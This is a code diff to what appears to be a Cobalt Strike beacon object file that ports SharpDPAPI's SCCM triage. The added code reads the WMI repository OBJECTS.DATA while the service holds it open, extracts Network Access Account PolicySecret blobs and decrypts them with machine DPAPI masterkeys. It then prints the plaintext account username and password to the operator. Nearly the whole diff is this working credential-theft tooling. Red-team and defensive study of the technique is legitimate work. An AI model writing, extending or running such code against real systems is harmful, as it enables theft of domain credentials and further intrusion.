@@ -11,12 +11,17 @@
 #include "beacon.h"
 
 /* ---- Internal: read file into buffer ---- */
-static BOOL read_file_bytes(const wchar_t* path, BYTE** out_data, int* out_len) {
+
+/* read_file_bytes_ex — read an entire file into a freshly allocated buffer
+ * Args: path = file to read, share_mode = FILE_SHARE_* flags for CreateFileW,
+ *       out_data = receives buffer (caller frees with intFree), out_len = receives size */
+static BOOL read_file_bytes_ex(const wchar_t* path, DWORD share_mode,
+                               BYTE** out_data, int* out_len) {
     HANDLE hFile;
     DWORD size, read;
 
 #ifdef BOF
-    hFile = KERNEL32$CreateFileW(path, GENERIC_READ, FILE_SHARE_READ, NULL,
+    hFile = KERNEL32$CreateFileW(path, GENERIC_READ, share_mode, NULL,
                                   OPEN_EXISTING, 0, NULL);
     if (hFile == INVALID_HANDLE_VALUE) return FALSE;
 
@@ -38,7 +43,7 @@ static BOOL read_file_bytes(const wchar_t* path, BYTE** out_data, int* out_len) 
 
     KERNEL32$CloseHandle(hFile);
 #else
-    hFile = CreateFileW(path, GENERIC_READ, FILE_SHARE_READ, NULL,
+    hFile = CreateFileW(path, GENERIC_READ, share_mode, NULL,
                          OPEN_EXISTING, 0, NULL);
     if (hFile == INVALID_HANDLE_VALUE) return FALSE;
 
@@ -60,6 +65,12 @@ static BOOL read_file_bytes(const wchar_t* path, BYTE** out_data, int* out_len) 
 
     *out_len = (int)size;
     return TRUE;
+}
+
+/* read_file_bytes — read a file opened with read-only sharing
+ * Args: path = file to read, out_data = receives buffer, out_len = receives size */
+static BOOL read_file_bytes(const wchar_t* path, BYTE** out_data, int* out_len) {
+    return read_file_bytes_ex(path, FILE_SHARE_READ, out_data, out_len);
 }
 
 /* ---- Internal: enumerate files in a directory ---- */
@@ -769,9 +780,140 @@ BOOL triage_search(MASTERKEY_CACHE* cache,
     return FALSE;
 }
 
+/* sccm_ci_find — case-insensitive search for an ASCII pattern in a byte buffer
+ * Args: haystack/haystack_len = buffer to scan, needle/needle_len = ASCII pattern
+ * Returns offset of the first match, or -1 */
+static int sccm_ci_find(const BYTE* haystack, int haystack_len,
+                        const char* needle, int needle_len) {
+    if (!haystack || !needle || needle_len <= 0 || haystack_len < needle_len) return -1;
+
+    int first = tolower((BYTE)needle[0]);
+    for (int i = 0; i <= haystack_len - needle_len; i++) {
+        if (tolower(haystack[i]) != first) continue;
+        int j = 1;
+        for (; j < needle_len; j++) {
+            if (tolower(haystack[i + j]) != tolower((BYTE)needle[j])) break;
+        }
+        if (j == needle_len) return i;
+    }
+    return -1;
+}
+
+/* sccm_decrypt_naa_blob — hex-decode a PolicySecret blob, strip its 4-byte length
+ * prefix and decrypt it as a DPAPI blob (SharpDPAPI NAADecrypt)
+ * Args: hex = null-terminated hex string from the CDATA section,
+ *       label = display label, cache = decrypted machine masterkeys */
+static void sccm_decrypt_naa_blob(const char* hex, const char* label,
+                                  MASTERKEY_CACHE* cache) {
+    int blob_len = 0;
+    BYTE* blob = hex_to_bytes(hex, &blob_len);
+    if (!blob || blob_len <= 4) {
+        BeaconPrintf(CALLBACK_ERROR, "    [!] Invalid %s blob\n", label);
+        if (blob) intFree(blob);
+        return;
+    }
+
+    char* dec = NULL;
+    int dec_len = 0;
+    describe_dpapi_blob(blob + 4, blob_len - 4, cache, FALSE, &dec, &dec_len);
+    intFree(blob);
+
+    if (!dec || dec_len <= 0) {
+        BeaconPrintf(CALLBACK_ERROR, "    [!] %s decryption failed\n", label);
+        return;
+    }
+
+    /* Unicode heuristic: mostly-zero odd bytes means UTF-16LE */
+    int odd = 0, zeros = 0;
+    for (int i = 1; i < dec_len; i += 2) {
+        odd++;
+        if (((BYTE*)dec)[i] == 0) zeros++;
+    }
+
+    if (odd > 0 && zeros * 2 >= odd) {
+        /* SharpDPAPI trims the decoded string at the last NUL byte */
+        int use_len = dec_len;
+        for (int i = dec_len - 1; i > 1; i--) {
+            if (((BYTE*)dec)[i] == 0) { use_len = i; break; }
+        }
+        use_len &= ~1;
+
+        char* utf8 = wide_to_utf8_n((wchar_t*)dec, use_len / 2);
+        BeaconPrintf(CALLBACK_OUTPUT, "    %s : %s\n", label, utf8 ? utf8 : "?");
+        if (utf8) intFree(utf8);
+    } else {
+        char* hex_out = bytes_to_hex((BYTE*)dec, dec_len);
+        BeaconPrintf(CALLBACK_OUTPUT, "    %s : %s\n", label, hex_out ? hex_out : "?");
+        if (hex_out) intFree(hex_out);
+    }
+
+    intFree(dec);
+}
+
 BOOL triage_sccm(MASTERKEY_CACHE* cache, const wchar_t* target) {
-    BeaconPrintf(CALLBACK_OUTPUT, "[*] SCCM credential triage (not yet implemented)\n");
-    return FALSE;
+    /* SharpDPAPI ParseFile: extract NAA PolicySecret blobs from the WMI
+     * repository OBJECTS.DATA file and decrypt them with machine masterkeys */
+    static const char NAA_MARKER[] = "CCM_NetworkAccessAccount";
+    static const char PS_PREFIX[] = "<PolicySecret Version=\"1\"><![CDATA[";
+    static const char PS_SUFFIX[] = "]]></PolicySecret>";
+    static const wchar_t DEFAULT_OBJECTS[] = L"C:\\Windows\\System32\\wbem\\Repository\\OBJECTS.DATA";
+    static const char* LABELS[2] = { "Plaintext NAA Username", "Plaintext NAA Password" };
+
+    const wchar_t* path = (target && target[0]) ? target : DEFAULT_OBJECTS;
+
+    char* path_str = wide_to_utf8(path);
+    BeaconPrintf(CALLBACK_OUTPUT, "\n[*] Triaging SCCM OBJECTS.DATA file: %s\n",
+                 path_str ? path_str : "?");
+    if (path_str) intFree(path_str);
+
+    /* Winmgmt holds OBJECTS.DATA open — request write sharing like SharpDPAPI */
+    BYTE* data = NULL;
+    int data_len = 0;
+    if (!read_file_bytes_ex(path, FILE_SHARE_READ | FILE_SHARE_WRITE, &data, &data_len)) {
+        BeaconPrintf(CALLBACK_ERROR, "[!] Failed to read OBJECTS.DATA file\n");
+        return FALSE;
+    }
+
+    int pos = 0;
+    int accounts = 0;
+
+    while (pos < data_len) {
+        int rel = sccm_ci_find(data + pos, data_len - pos,
+                               NAA_MARKER, sizeof(NAA_MARKER) - 1);
+        if (rel < 0) break;
+        pos += rel + (sizeof(NAA_MARKER) - 1);
+
+        accounts++;
+        BeaconPrintf(CALLBACK_OUTPUT, "\n[*] Triaging SCCM Network Access Account Credentials\n");
+
+        /* Each NAA record holds two PolicySecret blobs: username then password */
+        for (int b = 0; b < 2; b++) {
+            int ps = array_index_of(data + pos, data_len - pos,
+                                    (const BYTE*)PS_PREFIX, sizeof(PS_PREFIX) - 1);
+            if (ps < 0) break;
+            int hex_start = pos + ps + (sizeof(PS_PREFIX) - 1);
+
+            int se = array_index_of(data + hex_start, data_len - hex_start,
+                                    (const BYTE*)PS_SUFFIX, sizeof(PS_SUFFIX) - 1);
+            if (se <= 0) break;
+
+            char* hex = (char*)intAlloc(se + 1);
+            if (!hex) break;
+            memcpy(hex, data + hex_start, se);
+            hex[se] = '\0';
+
+            sccm_decrypt_naa_blob(hex, LABELS[b], cache);
+            intFree(hex);
+
+            pos = hex_start + se + (sizeof(PS_SUFFIX) - 1);
+        }
+    }
+
+    if (accounts == 0)
+        BeaconPrintf(CALLBACK_OUTPUT, "\n[x] No \"NetworkAccessAccount\" match found!\n");
+
+    intFree(data);
+    return (accounts > 0);
 }
 
 BOOL triage_user_full(MASTERKEY_CACHE* cache,
